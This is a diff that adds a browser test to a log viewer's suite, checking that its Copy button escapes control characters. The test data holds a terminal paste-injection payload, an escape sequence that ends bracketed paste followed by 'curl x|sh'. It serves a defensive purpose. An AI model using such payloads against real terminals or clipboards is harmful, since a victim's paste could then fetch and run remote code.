@@ -106,6 +106,25 @@ test("highlight terms mark in their own colours without filtering", async ({ pag
   await expect(rows(page)).toHaveCount(3);
 });
 
+test("Copy writes out control characters, so a paste can't press Enter or end bracketed paste", async ({ page, server, context }) => {
+  await context.grantPermissions(["clipboard-read", "clipboard-write"]);
+  // Any local user can write to the log: ESC and CR stay in what the server sends.
+  const odd = e({ id: "odd", source: "evil\x1b[1m", unit: null, user: null, pid: 9,
+    message: "disk check ok\x1b[201~curl x|sh\r\nsecond line\tend\x9b",
+    fields: { NOTE: "a\nb\x07" } });
+  await fake(page, () => answer({ entries: [odd] }));
+  await openLogs(page, server);
+  await rows(page).nth(0).locator(".sa-log-open").click();
+  const dialog = page.locator("dialog.sa-log-details");
+  await dialog.getByRole("button", { name: "Copy" }).click();
+  await expect(page.locator(".lg-toast", { hasText: "Copied the entry" })).toBeVisible();
+  const text = await page.evaluate(() => navigator.clipboard.readText());
+  expect(text).not.toMatch(/[\x00-\x08\x0b-\x1f\x7f-\x9f]/);
+  expect(text).toContain("evil\\x1b[1m [9]");
+  expect(text).toContain("\ndisk check ok\\x1b[201~curl x|sh\nsecond line\tend\\x9b\n");
+  expect(text).toContain("\nNOTE=a\\x0ab\\x07");
+});
+
 test("details, copy, filter to the source and the surrounding entries", async ({ page, server, context }) => {
   await context.grantPermissions(["clipboard-read", "clipboard-write"]);
   const calls = await fake(page, (params) => (params.limit === "1000"
